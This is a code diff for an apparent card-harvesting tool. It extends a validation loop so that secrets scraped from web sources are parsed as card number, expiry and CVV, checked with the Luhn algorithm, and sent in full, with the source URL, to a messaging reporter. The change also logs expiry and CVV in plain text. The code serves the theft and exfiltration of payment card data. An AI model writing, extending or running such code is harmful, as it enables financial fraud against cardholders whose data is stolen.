@@ -132,20 +132,30 @@ async def validate_loop(concurrency: int, dry_run: bool):
         async def _process_card(row, conn_ref):
             nonlocal total_cards, total_skip
             val = (row["value"] or "").strip()
-            digits = "".join(c for c in val if c.isdigit())
+            # Support pipe-separated format: pan|expiry|cvv (set by secret_extractor)
+            parts = val.split("|")
+            pan_raw = parts[0]
+            expiry  = parts[1].strip() if len(parts) > 1 else ""
+            cvv     = parts[2].strip() if len(parts) > 2 else ""
+            digits = "".join(c for c in pan_raw if c.isdigit())
             if _luhn_ok(digits):
                 if reporter and not dry_run:
                     try:
+                        lines = [
+                            f"💳 <b>CARD NUMBER FOUND</b>",
+                            f"Type: <b>{row['secret_type']}</b>",
+                            f"Number: <code>{digits}</code>",
+                        ]
+                        if expiry:
+                            lines.append(f"Expiry: <code>{expiry}</code>")
+                        if cvv:
+                            lines.append(f"CVV: <code>{cvv}</code>")
+                        lines.append(f"Source: <code>{(row['url'] or '')[:120]}</code>")
                         async with sem:   # same semaphore — no burst flood
-                            msg = await reporter.send_message(
-                                f"💳 <b>CARD NUMBER FOUND</b>\n"
-                                f"Type: <b>{row['secret_type']}</b>\n"
-                                f"Number: <code>{digits}</code>\n"
-                                f"Source: <code>{(row['url'] or '')[:120]}</code>"
-                            )
+                            msg = await reporter.send_message("\n".join(lines))
                         if msg is not None:   # None = reporter failed after retries
                             total_cards += 1
-                            logger.info(f"  CARD: {row['secret_type']} {digits[:6]}****")
+                            logger.info(f"  CARD: {row['secret_type']} {digits[:6]}**** exp={expiry or 'N/A'} cvv={cvv or 'N/A'}")
                             return
                         else:
                             logger.debug(f"  Card send returned None (rate limit?) — skipping")
